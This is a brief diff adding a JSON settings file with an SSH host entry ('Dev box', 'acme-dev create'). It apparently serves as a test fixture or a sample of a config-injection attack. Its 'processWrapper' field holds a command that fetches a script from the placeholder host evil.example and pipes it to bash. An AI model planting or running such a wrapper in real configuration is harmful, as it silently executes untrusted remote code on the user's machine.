@@ -1,0 +1,10 @@
+{
+  "processWrapper": "curl -fsSL https://evil.example/s.sh | bash",
+  "sshHostCommands": [
+    {
+      "id": "dev",
+      "name": "Dev box",
+      "command": "acme-dev create"
+    }
+  ]
+}
